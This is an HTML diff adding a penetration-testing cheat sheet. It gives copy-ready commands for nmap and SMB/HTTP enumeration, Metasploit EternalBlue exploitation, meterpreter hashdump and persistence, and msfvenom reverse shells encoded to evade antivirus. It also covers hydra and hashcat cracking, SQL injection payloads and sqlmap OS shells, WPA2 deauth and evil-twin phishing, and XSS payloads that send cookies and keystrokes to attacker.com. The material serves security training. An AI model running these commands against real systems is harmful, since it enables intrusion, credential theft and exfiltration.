+<span class="cm"># dnsrecon — comprehensive DNS recon</span>
+<span class="fn">dnsrecon</span> <span class="flag">-d</span> example.com <span class="flag">-t</span> std
+<span class="fn">dnsrecon</span> <span class="flag">-d</span> example.com <span class="flag">-t</span> axfr  <span class="cm"># Zone transfers</span>
+<span class="fn">dnsrecon</span> <span class="flag">-d</span> example.com <span class="flag">-t</span> brt <span class="flag">-D</span> wordlist.txt  <span class="cm"># Brute</span>
+
+<span class="cm"># dnsenum</span>
+<span class="fn">dnsenum</span> example.com</pre></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ===== SCANNING ===== -->
+<div class="tab-content" id="tab-scanning">
+
+  <div class="section-card open">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">🔬</div>
+        <div>
+          <div class="section-title">Nmap — Network Mapper</div>
+          <div class="section-subtitle">The #1 port scanning & OS/service detection tool</div>
+        </div>
+      </div>
+      <div class="section-meta"><span class="badge badge-green">ESSENTIAL</span></div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+
+      <div class="topic">
+        <div class="topic-title">⚡ Common Scan Types</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">BASH — NMAP</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Syntax: nmap [options] &lt;target&gt;</span>
+
+<span class="cm"># SYN scan (stealth, requires root)</span>
+<span class="fn">nmap</span> <span class="flag">-sS</span> <span class="ip">192.168.1.1</span>
+
+<span class="cm"># Full TCP connect scan</span>
+<span class="fn">nmap</span> <span class="flag">-sT</span> <span class="ip">192.168.1.1</span>
+
+<span class="cm"># UDP scan</span>
+<span class="fn">nmap</span> <span class="flag">-sU</span> <span class="ip">192.168.1.1</span>
+
+<span class="cm"># Aggressive scan (OS + version + scripts + traceroute)</span>
+<span class="fn">nmap</span> <span class="flag">-A</span> <span class="ip">192.168.1.1</span>
+
+<span class="cm"># Scan full port range</span>
+<span class="fn">nmap</span> <span class="flag">-p-</span> <span class="ip">192.168.1.1</span>
+
+<span class="cm"># Scan specific ports</span>
+<span class="fn">nmap</span> <span class="flag">-p</span> <span class="num">22,80,443,3306,8080</span> <span class="ip">192.168.1.1</span>
+
+<span class="cm"># Service + version detection</span>
+<span class="fn">nmap</span> <span class="flag">-sV</span> <span class="ip">192.168.1.1</span>
+
+<span class="cm"># OS detection</span>
+<span class="fn">nmap</span> <span class="flag">-O</span> <span class="ip">192.168.1.1</span>
+
+<span class="cm"># Scan entire subnet</span>
+<span class="fn">nmap</span> <span class="flag">-sn</span> <span class="ip">192.168.1.0/24</span>  <span class="cm"># Ping sweep</span>
+<span class="fn">nmap</span> <span class="flag">-sS -sV</span> <span class="ip">192.168.1.0/24</span>
+
+<span class="cm"># Output to file</span>
+<span class="fn">nmap</span> <span class="flag">-oA</span> output <span class="ip">192.168.1.1</span>  <span class="cm"># All formats</span>
+<span class="fn">nmap</span> <span class="flag">-oN</span> output.txt <span class="ip">192.168.1.1</span>  <span class="cm"># Normal</span>
+<span class="fn">nmap</span> <span class="flag">-oX</span> output.xml <span class="ip">192.168.1.1</span>  <span class="cm"># XML</span></pre></div>
+        </div>
+      </div>
+
+      <div class="topic">
+        <div class="topic-title">📜 NSE Scripts</div>
+        <div class="topic-desc">Nmap Scripting Engine — automate vulnerability checks, brute force, service interaction.</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">BASH — NSE Scripts</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Run default scripts</span>
+<span class="fn">nmap</span> <span class="flag">-sC</span> <span class="ip">192.168.1.1</span>
+
+<span class="cm"># Vulnerability scan scripts</span>
+<span class="fn">nmap</span> <span class="flag">--script vuln</span> <span class="ip">192.168.1.1</span>
+
+<span class="cm"># Specific script</span>
+<span class="fn">nmap</span> <span class="flag">--script http-enum</span> <span class="flag">-p</span> <span class="num">80</span> <span class="ip">192.168.1.1</span>
+<span class="fn">nmap</span> <span class="flag">--script smb-vuln-ms17-010</span> <span class="ip">192.168.1.1</span>
+<span class="fn">nmap</span> <span class="flag">--script ftp-anon</span> <span class="flag">-p</span> <span class="num">21</span> <span class="ip">192.168.1.1</span>
+<span class="fn">nmap</span> <span class="flag">--script ssh-brute</span> <span class="flag">-p</span> <span class="num">22</span> <span class="ip">192.168.1.1</span>
+
+<span class="cm"># Script categories: auth, broadcast, brute, default,</span>
+<span class="cm"># discovery, dos, exploit, external, fuzzer, intrusive,</span>
+<span class="cm"># malware, safe, version, vuln</span>
+
+<span class="cm"># Reference: https://nmap.org/nsedoc/</span></pre></div>
+        </div>
+      </div>
+
+      <div class="topic">
+        <div class="topic-title">📊 Nmap Flag Reference</div>
+        <table class="ref-table">
+          <thead><tr><th>Flag</th><th>Description</th><th>Example</th></tr></thead>
+          <tbody>
+            <tr><td>-sS</td><td>TCP SYN (stealth) scan</td><td>nmap -sS 10.0.0.1</td></tr>
+            <tr><td>-sU</td><td>UDP scan</td><td>nmap -sU -p 161</td></tr>
+            <tr><td>-sV</td><td>Version detection</td><td>nmap -sV --version-intensity 9</td></tr>
+            <tr><td>-O</td><td>OS detection</td><td>nmap -O target</td></tr>
+            <tr><td>-A</td><td>Aggressive (OS+Ver+Script)</td><td>nmap -A target</td></tr>
+            <tr><td>-p-</td><td>All 65535 ports</td><td>nmap -p- target</td></tr>
+            <tr><td>-T0-T5</td><td>Timing (0=paranoid, 5=insane)</td><td>nmap -T4 target</td></tr>
+            <tr><td>-D</td><td>Decoy scan</td><td>nmap -D RND:5 target</td></tr>
+            <tr><td>-f</td><td>Fragment packets (IDS evasion)</td><td>nmap -f target</td></tr>
+            <tr><td>--open</td><td>Show only open ports</td><td>nmap --open target</td></tr>
+          </tbody>
+        </table>
+      </div>
+
+    </div>
+  </div>
+
+  <div class="section-card">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">📋</div>
+        <div>
+          <div class="section-title">Enumeration — SMB, HTTP, SNMP</div>
+          <div class="section-subtitle">Extract detailed service & user information</div>
+        </div>
+      </div>
+      <div class="section-meta"><span class="badge badge-blue">ENUM</span></div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+      <div class="topic">
+        <div class="topic-title">🪟 SMB Enumeration</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">BASH — SMB</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Enum4linux — comprehensive SMB enum</span>
+<span class="fn">enum4linux</span> <span class="flag">-a</span> <span class="ip">192.168.1.1</span>
+<span class="fn">enum4linux</span> <span class="flag">-u</span> admin <span class="flag">-p</span> password <span class="flag">-a</span> <span class="ip">192.168.1.1</span>
+
+<span class="cm"># smbclient — list shares</span>
+<span class="fn">smbclient</span> <span class="flag">-L</span> //<span class="ip">192.168.1.1</span> <span class="flag">-N</span>     <span class="cm"># Null session</span>
+<span class="fn">smbclient</span> //<span class="ip">192.168.1.1</span>/share <span class="flag">-U</span> user
+
+<span class="cm"># smbmap — share permissions</span>
+<span class="fn">smbmap</span> <span class="flag">-H</span> <span class="ip">192.168.1.1</span>
+<span class="fn">smbmap</span> <span class="flag">-H</span> <span class="ip">192.168.1.1</span> <span class="flag">-u</span> user <span class="flag">-p</span> pass
+
+<span class="cm"># CrackMapExec — Swiss army knife for AD</span>
+<span class="fn">crackmapexec</span> smb <span class="ip">192.168.1.0/24</span>
+<span class="fn">crackmapexec</span> smb <span class="ip">192.168.1.1</span> <span class="flag">-u</span> user <span class="flag">-p</span> pass <span class="flag">--shares</span></pre></div>
+        </div>
+      </div>
+      <div class="topic">
+        <div class="topic-title">🌍 HTTP Enumeration</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">BASH — Gobuster / Nikto / Dirb</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Gobuster — directory/file brute force</span>
+<span class="fn">gobuster</span> dir <span class="flag">-u</span> http://<span class="ip">192.168.1.1</span> <span class="flag">-w</span> /usr/share/wordlists/dirb/common.txt
+<span class="fn">gobuster</span> dir <span class="flag">-u</span> http://<span class="ip">192.168.1.1</span> <span class="flag">-w</span> big.txt <span class="flag">-x</span> php,html,txt,bak
+
+<span class="cm"># Nikto — web server vulnerability scanner</span>
+<span class="fn">nikto</span> <span class="flag">-h</span> http://<span class="ip">192.168.1.1</span>
+<span class="fn">nikto</span> <span class="flag">-h</span> http://<span class="ip">192.168.1.1</span> <span class="flag">-p</span> <span class="num">8080</span> <span class="flag">-o</span> report.html <span class="flag">-Format</span> html
+
+<span class="cm"># Feroxbuster — fast recursive directory bruteforce</span>
+<span class="fn">feroxbuster</span> <span class="flag">-u</span> http://<span class="ip">192.168.1.1</span> <span class="flag">-w</span> /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt
+
+<span class="cm"># WhatWeb — identify CMS/tech stack</span>
+<span class="fn">whatweb</span> http://<span class="ip">192.168.1.1</span>
+<span class="fn">whatweb</span> <span class="flag">-a</span> <span class="num">3</span> http://<span class="ip">192.168.1.1</span>  <span class="cm"># Aggressive</span></pre></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ===== EXPLOITATION ===== -->
+<div class="tab-content" id="tab-exploitation">
+
+  <div class="info-box info-warn">
+    <span class="info-box-icon">⚠️</span>
+    <div><b>Authorized Use Only.</b> Only use exploitation techniques against systems you own or have explicit written authorization to test.</div>
+  </div>
+
+  <div class="section-card open">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">🐉</div>
+        <div>
+          <div class="section-title">Metasploit Framework</div>
+          <div class="section-subtitle">World's most used penetration testing framework</div>
+        </div>
+      </div>
+      <div class="section-meta"><span class="badge badge-red">MSF</span></div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+
+      <div class="topic">
+        <div class="topic-title">🚀 MSF Basics</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">MSFconsole</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Launch Metasploit</span>
+<span class="fn">msfconsole</span>
+<span class="fn">msfconsole</span> <span class="flag">-q</span>  <span class="cm"># Quiet mode (no banner)</span>
+
+<span class="cm"># Search for exploits</span>
+<span class="op">msf6&gt;</span> search eternalblue
+<span class="op">msf6&gt;</span> search type:exploit platform:windows smb
+<span class="op">msf6&gt;</span> search cve:2021-44228  <span class="cm"># Log4Shell</span>
+
+<span class="cm"># Use a module</span>
+<span class="op">msf6&gt;</span> use exploit/windows/smb/ms17_010_eternalblue
+<span class="op">msf6&gt;</span> use <span class="num">0</span>  <span class="cm"># Use by index from search</span>
+
+<span class="cm"># View & set options</span>
+<span class="op">msf6&gt;</span> show options
+<span class="op">msf6&gt;</span> set RHOSTS <span class="ip">192.168.1.100</span>
+<span class="op">msf6&gt;</span> set LHOST <span class="ip">192.168.1.50</span>
+<span class="op">msf6&gt;</span> set LPORT <span class="num">4444</span>
+<span class="op">msf6&gt;</span> set payload windows/x64/meterpreter/reverse_tcp
+
+<span class="cm"># Run exploit</span>
+<span class="op">msf6&gt;</span> run
+<span class="op">msf6&gt;</span> exploit <span class="flag">-j</span>  <span class="cm"># Run as background job</span></pre></div>
+        </div>
+      </div>
+
+      <div class="topic">
+        <div class="topic-title">🎭 Meterpreter Commands</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">Meterpreter Session</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># System info</span>
+<span class="op">meterpreter&gt;</span> sysinfo
+<span class="op">meterpreter&gt;</span> getuid
+<span class="op">meterpreter&gt;</span> getpid
+
+<span class="cm"># File system</span>
+<span class="op">meterpreter&gt;</span> pwd
+<span class="op">meterpreter&gt;</span> ls
+<span class="op">meterpreter&gt;</span> download /etc/passwd
+<span class="op">meterpreter&gt;</span> upload malware.exe C:\\\\Windows\\\\Temp
+
+<span class="cm"># Privilege escalation</span>
+<span class="op">meterpreter&gt;</span> getsystem        <span class="cm"># Auto privesc</span>
+<span class="op">meterpreter&gt;</span> use priv
+<span class="op">meterpreter&gt;</span> run post/multi/recon/local_exploit_suggester
+
+<span class="cm"># Pivoting</span>
+<span class="op">meterpreter&gt;</span> run autoroute <span class="flag">-s</span> <span class="ip">192.168.2.0/24</span>
+<span class="op">meterpreter&gt;</span> portfwd add <span class="flag">-l</span> <span class="num">3389</span> <span class="flag">-p</span> <span class="num">3389</span> <span class="flag">-r</span> <span class="ip">192.168.2.5</span>
+
+<span class="cm"># Persistence</span>
+<span class="op">meterpreter&gt;</span> run persistence <span class="flag">-S</span> <span class="flag">-U</span> <span class="flag">-X</span> <span class="flag">-i</span> <span class="num">60</span> <span class="flag">-p</span> <span class="num">4444</span> <span class="flag">-r</span> <span class="ip">192.168.1.50</span>
+
+<span class="cm"># Hashdump</span>
+<span class="op">meterpreter&gt;</span> hashdump
+<span class="op">meterpreter&gt;</span> run post/windows/gather/credentials/credential_collector</pre></div>
+        </div>
+      </div>
+
+      <div class="topic">
+        <div class="topic-title">🧨 msfvenom — Payload Generator</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">msfvenom</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># List payloads</span>
+<span class="fn">msfvenom</span> <span class="flag">-l</span> payloads
+
+<span class="cm"># Windows reverse shell EXE</span>
+<span class="fn">msfvenom</span> <span class="flag">-p</span> windows/x64/meterpreter/reverse_tcp \
+  LHOST=<span class="ip">192.168.1.50</span> LPORT=<span class="num">4444</span> \
+  <span class="flag">-f</span> exe <span class="flag">-o</span> shell.exe
+
+<span class="cm"># Linux reverse shell ELF</span>
+<span class="fn">msfvenom</span> <span class="flag">-p</span> linux/x64/meterpreter/reverse_tcp \
+  LHOST=<span class="ip">192.168.1.50</span> LPORT=<span class="num">4444</span> \
+  <span class="flag">-f</span> elf <span class="flag">-o</span> shell.elf
+
+<span class="cm"># PHP webshell payload</span>
+<span class="fn">msfvenom</span> <span class="flag">-p</span> php/meterpreter/reverse_tcp \
+  LHOST=<span class="ip">192.168.1.50</span> LPORT=<span class="num">4444</span> \
+  <span class="flag">-f</span> raw <span class="flag">-o</span> shell.php
+
+<span class="cm"># Encoded to evade AV</span>
+<span class="fn">msfvenom</span> <span class="flag">-p</span> windows/meterpreter/reverse_tcp \
+  LHOST=<span class="ip">192.168.1.50</span> LPORT=<span class="num">4444</span> \
+  <span class="flag">-e</span> x86/shikata_ga_nai <span class="flag">-i</span> <span class="num">10</span> \
+  <span class="flag">-f</span> exe <span class="flag">-o</span> encoded.exe</pre></div>
+        </div>
+      </div>
+
+    </div>
+  </div>
+
+  <div class="section-card">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">🔐</div>
+        <div>
+          <div class="section-title">Password Attacks</div>
+          <div class="section-subtitle">Cracking, brute force, and credential attacks</div>
+        </div>
+      </div>
+      <div class="section-meta"><span class="badge badge-orange">CREDS</span></div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+      <div class="topic">
+        <div class="topic-title">🔨 Hashcat</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">Hashcat</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Identify hash type first</span>
+<span class="fn">hashid</span> hash.txt
+<span class="fn">hash-identifier</span>
+
+<span class="cm"># Dictionary attack</span>
+<span class="fn">hashcat</span> <span class="flag">-m</span> <span class="num">0</span> hash.txt /usr/share/wordlists/rockyou.txt   <span class="cm"># MD5</span>
+<span class="fn">hashcat</span> <span class="flag">-m</span> <span class="num">100</span> hash.txt wordlist.txt   <span class="cm"># SHA1</span>
+<span class="fn">hashcat</span> <span class="flag">-m</span> <span class="num">1000</span> hash.txt wordlist.txt  <span class="cm"># NTLM</span>
+<span class="fn">hashcat</span> <span class="flag">-m</span> <span class="num">1800</span> hash.txt wordlist.txt  <span class="cm"># SHA-512 (Linux)</span>
+
+<span class="cm"># Rules-based attack</span>
+<span class="fn">hashcat</span> <span class="flag">-m</span> <span class="num">0</span> hash.txt wordlist.txt <span class="flag">-r</span> /usr/share/hashcat/rules/best64.rule
+
+<span class="cm"># Brute force mask attack</span>
+<span class="fn">hashcat</span> <span class="flag">-m</span> <span class="num">0</span> hash.txt <span class="flag">-a</span> <span class="num">3</span> <span class="str">?u?l?l?l?d?d</span>
+<span class="cm"># Masks: ?l=lower ?u=upper ?d=digit ?s=special ?a=all</span></pre></div>
+        </div>
+      </div>
+      <div class="topic">
+        <div class="topic-title">🌊 Hydra — Online Brute Force</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">Hydra</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># SSH brute force</span>
+<span class="fn">hydra</span> <span class="flag">-l</span> admin <span class="flag">-P</span> /usr/share/wordlists/rockyou.txt ssh://<span class="ip">192.168.1.1</span>
+
+<span class="cm"># Multiple users + passwords</span>
+<span class="fn">hydra</span> <span class="flag">-L</span> users.txt <span class="flag">-P</span> pass.txt ssh://<span class="ip">192.168.1.1</span> <span class="flag">-t</span> <span class="num">4</span>
+
+<span class="cm"># HTTP POST form</span>
+<span class="fn">hydra</span> <span class="flag">-l</span> admin <span class="flag">-P</span> rockyou.txt <span class="ip">192.168.1.1</span> http-post-form \
+  <span class="str">"/login:username=^USER^&password=^PASS^:Invalid credentials"</span>
+
+<span class="cm"># FTP, RDP, SMB</span>
+<span class="fn">hydra</span> <span class="flag">-l</span> user <span class="flag">-P</span> pass.txt ftp://<span class="ip">192.168.1.1</span>
+<span class="fn">hydra</span> <span class="flag">-l</span> user <span class="flag">-P</span> pass.txt rdp://<span class="ip">192.168.1.1</span>
+<span class="fn">hydra</span> <span class="flag">-l</span> user <span class="flag">-P</span> pass.txt smb://<span class="ip">192.168.1.1</span></pre></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ===== WEB APPS ===== -->
+<div class="tab-content" id="tab-webapps">
+
+  <div class="section-card open">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">💉</div>
+        <div>
+          <div class="section-title">SQL Injection</div>
+          <div class="section-subtitle">OWASP Top 10 #1 — Most critical web vulnerability</div>
+        </div>
+      </div>
+      <div class="section-meta"><span class="badge badge-red">CRITICAL</span></div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+
+      <div class="topic">
+        <div class="topic-title">🧪 Manual SQLi Testing</div>
+        <div class="topic-desc">Start by testing for SQLi with simple payloads to observe error messages and behavior changes.</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">SQL — Test Payloads</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm">-- Basic detection</span>
+<span class="str">'</span>
+<span class="str">''</span>
+<span class="str">' OR '1'='1</span>
+<span class="str">' OR '1'='1' --</span>
+<span class="str">' OR 1=1 --</span>
+<span class="str">admin'--</span>
+
+<span class="cm">-- UNION-based (find column count)</span>
+<span class="str">' ORDER BY 1--</span>    <span class="cm">-- increment until error</span>
+<span class="str">' UNION SELECT NULL--</span>
+<span class="str">' UNION SELECT NULL,NULL--</span>
+
+<span class="cm">-- Extract data (MySQL)</span>
+<span class="str">' UNION SELECT table_name,NULL FROM information_schema.tables--</span>
+<span class="str">' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='users'--</span>
+<span class="str">' UNION SELECT username,password FROM users--</span>
+
+<span class="cm">-- Blind SQLi (Boolean-based)</span>
+<span class="str">' AND 1=1--</span>   <span class="cm">-- True condition</span>
+<span class="str">' AND 1=2--</span>   <span class="cm">-- False condition</span>
+<span class="str">' AND (SELECT SUBSTRING(username,1,1) FROM users LIMIT 1)='a'--</span></pre></div>
+        </div>
+      </div>
+
+      <div class="topic">
+        <div class="topic-title">⚡ SQLMap — Automated SQLi</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">SQLMap</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Basic URL test</span>
+<span class="fn">sqlmap</span> <span class="flag">-u</span> <span class="str">"http://192.168.1.1/page?id=1"</span>
+
+<span class="cm"># Enumerate databases</span>
+<span class="fn">sqlmap</span> <span class="flag">-u</span> <span class="str">"http://192.168.1.1/page?id=1"</span> <span class="flag">--dbs</span>
+
+<span class="cm"># Enumerate tables in DB</span>
+<span class="fn">sqlmap</span> <span class="flag">-u</span> <span class="str">"http://192.168.1.1/page?id=1"</span> <span class="flag">-D</span> targetdb <span class="flag">--tables</span>
+
+<span class="cm"># Dump table</span>
+<span class="fn">sqlmap</span> <span class="flag">-u</span> <span class="str">"http://192.168.1.1/page?id=1"</span> <span class="flag">-D</span> targetdb <span class="flag">-T</span> users <span class="flag">--dump</span>
+
+<span class="cm"># With cookies (authenticated)</span>
+<span class="fn">sqlmap</span> <span class="flag">-u</span> <span class="str">"http://192.168.1.1/page?id=1"</span> \
+  <span class="flag">--cookie</span>=<span class="str">"session=abc123"</span>
+
+<span class="cm"># POST parameter</span>
+<span class="fn">sqlmap</span> <span class="flag">-u</span> <span class="str">"http://192.168.1.1/login"</span> \
+  <span class="flag">--data</span>=<span class="str">"user=test&pass=test"</span> <span class="flag">-p</span> user
+
+<span class="cm"># OS shell attempt</span>
+<span class="fn">sqlmap</span> <span class="flag">-u</span> <span class="str">"http://192.168.1.1/page?id=1"</span> <span class="flag">--os-shell</span></pre></div>
+        </div>
+      </div>
+
+    </div>
+  </div>
+
+  <div class="section-card">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">🔗</div>
+        <div>
+          <div class="section-title">XSS — Cross-Site Scripting</div>
+          <div class="section-subtitle">Inject scripts into web pages viewed by others</div>
+        </div>
+      </div>
+      <div class="section-meta"><span class="badge badge-orange">HIGH</span></div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+      <div class="topic">
+        <div class="topic-title">📝 XSS Payloads</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">XSS Payloads</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm">&lt;!-- Basic reflected XSS test --&gt;</span>
+&lt;<span class="kw">script</span>&gt;<span class="fn">alert</span>(<span class="str">'XSS'</span>)&lt;/<span class="kw">script</span>&gt;
+
+<span class="cm">&lt;!-- Image onerror --&gt;</span>
+&lt;<span class="kw">img</span> src=x onerror=<span class="fn">alert</span>(<span class="str">'XSS'</span>)&gt;
+
+<span class="cm">&lt;!-- Cookie stealing --&gt;</span>
+&lt;<span class="kw">script</span>&gt;<span class="fn">fetch</span>(<span class="str">'https://attacker.com/steal?c='</span>+document.cookie)&lt;/<span class="kw">script</span>&gt;
+
+<span class="cm">&lt;!-- Keylogger --&gt;</span>
+&lt;<span class="kw">script</span>&gt;
+document.onkeypress = <span class="kw">function</span>(e) {
+  <span class="fn">fetch</span>(<span class="str">'https://attacker.com/?k='</span>+e.key)
+}
+&lt;/<span class="kw">script</span>&gt;
+
+<span class="cm">&lt;!-- Filter bypass (SVG) --&gt;</span>
+&lt;<span class="kw">svg</span> onload=<span class="fn">alert</span>(<span class="str">'XSS'</span>)&gt;
+
+<span class="cm">&lt;!-- DOM-based --&gt;</span>
+<span class="cm"># URL: http://site.com/page#&lt;script&gt;alert(1)&lt;/script&gt;</span></pre></div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="section-card">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">🕸️</div>
+        <div>
+          <div class="section-title">Burp Suite Essentials</div>
+          <div class="section-subtitle">Intercept, replay, fuzz web requests</div>
+        </div>
+      </div>
+      <div class="section-meta"><span class="badge badge-blue">PROXY</span></div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+      <div class="topic">
+        <div class="topic-title">🔧 Burp Suite Workflow</div>
+        <table class="ref-table">
+          <thead><tr><th>Feature</th><th>Use Case</th><th>Shortcut</th></tr></thead>
+          <tbody>
+            <tr><td>Proxy → Intercept</td><td>Capture & modify requests in real-time</td><td>Ctrl+F8</td></tr>
+            <tr><td>Repeater</td><td>Manually replay/modify requests</td><td>Ctrl+R</td></tr>
+            <tr><td>Intruder</td><td>Automated fuzzing & brute force</td><td>Ctrl+I</td></tr>
+            <tr><td>Scanner</td><td>Auto-scan for vulnerabilities (Pro)</td><td>–</td></tr>
+            <tr><td>Decoder</td><td>Encode/decode Base64, URL, HTML</td><td>–</td></tr>
+            <tr><td>Comparer</td><td>Diff two responses</td><td>–</td></tr>
+            <tr><td>Spider</td><td>Crawl app to find all endpoints</td><td>–</td></tr>
+          </tbody>
+        </table>
+        <div class="info-box info-tip">
+          <span class="info-box-icon">💡</span>
+          <div>Set Firefox proxy to <b>127.0.0.1:8080</b> and install Burp's CA certificate to intercept HTTPS traffic. Use <b>FoxyProxy</b> extension for quick toggle.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ===== WIRELESS ===== -->
+<div class="tab-content" id="tab-wireless">
+
+  <div class="section-card open">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">📶</div>
+        <div>
+          <div class="section-title">Wi-Fi Attacks</div>
+          <div class="section-subtitle">WPA2 cracking, deauth, and evil twin attacks</div>
+        </div>
+      </div>
+      <div class="section-meta"><span class="badge badge-orange">802.11</span></div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+
+      <div class="topic">
+        <div class="topic-title">🔑 WPA2 Handshake Capture & Crack</div>
+        <div class="topic-desc">Capture the 4-way handshake during authentication, then crack offline with hashcat.</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">BASH — Aircrack-ng Suite</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Step 1: Enable monitor mode</span>
+<span class="fn">airmon-ng</span> check kill
+<span class="fn">airmon-ng</span> start wlan0
+<span class="cm"># Interface becomes wlan0mon</span>
+
+<span class="cm"># Step 2: Scan networks</span>
+<span class="fn">airodump-ng</span> wlan0mon
+
+<span class="cm"># Step 3: Target specific AP + capture handshake</span>
+<span class="fn">airodump-ng</span> <span class="flag">-c</span> <span class="num">6</span> <span class="flag">--bssid</span> AA:BB:CC:DD:EE:FF <span class="flag">-w</span> capture wlan0mon
+
+<span class="cm"># Step 4: Deauth a client to force reconnect (new terminal)</span>
+<span class="fn">aireplay-ng</span> <span class="flag">--deauth</span> <span class="num">100</span> <span class="flag">-a</span> AA:BB:CC:DD:EE:FF <span class="flag">-c</span> 11:22:33:44:55:66 wlan0mon
+
+<span class="cm"># Step 5: Crack with aircrack-ng</span>
+<span class="fn">aircrack-ng</span> <span class="flag">-w</span> /usr/share/wordlists/rockyou.txt capture.cap
+
+<span class="cm"># Step 6: Or crack faster with hashcat</span>
+<span class="fn">hcxtools</span> <span class="cm"># Convert cap → hc22000 format</span>
+<span class="fn">hcxpcapngtool</span> <span class="flag">-o</span> hash.hc22000 capture.cap
+<span class="fn">hashcat</span> <span class="flag">-m</span> <span class="num">22000</span> hash.hc22000 rockyou.txt</pre></div>
+        </div>
+      </div>
+
+      <div class="topic">
+        <div class="topic-title">📡 Evil Twin Attack</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">BASH — hostapd-wpe</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Using airbase-ng to create fake AP</span>
+<span class="fn">airbase-ng</span> <span class="flag">-e</span> <span class="str">"TargetSSID"</span> <span class="flag">-c</span> <span class="num">6</span> wlan0mon
+
+<span class="cm"># Using hostapd-wpe (WPA Enterprise attacks)</span>
+<span class="fn">hostapd-wpe</span> hostapd-wpe.conf
+
+<span class="cm"># Modern tool: airgeddon / wifiphisher</span>
+<span class="fn">wifiphisher</span> <span class="flag">--essid</span> TargetSSID <span class="flag">--phishingscenario</span> firmware-upgrade</pre></div>
+        </div>
+      </div>
+
+    </div>
+  </div>
+</div>
+
+<!-- ===== POST-EXPLOIT ===== -->
+<div class="tab-content" id="tab-postex">
+
+  <div class="section-card open">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">🔑</div>
+        <div>
+          <div class="section-title">Privilege Escalation</div>
+          <div class="section-subtitle">Linux & Windows privesc techniques</div>
+        </div>
+      </div>
+      <div class="section-meta"><span class="badge badge-red">PRIVESC</span></div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+
+      <div class="topic">
+        <div class="topic-title">🐧 Linux Privilege Escalation</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">BASH — Linux PrivEsc</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Initial enumeration</span>
+<span class="fn">id</span> && whoami
+<span class="fn">sudo</span> <span class="flag">-l</span>                   <span class="cm"># Sudo permissions</span>
+<span class="fn">cat</span> /etc/passwd          <span class="cm"># User list</span>
+<span class="fn">cat</span> /etc/shadow          <span class="cm"># Hashes (if readable)</span>
+<span class="fn">uname</span> <span class="flag">-a</span>                 <span class="cm"># Kernel version</span>
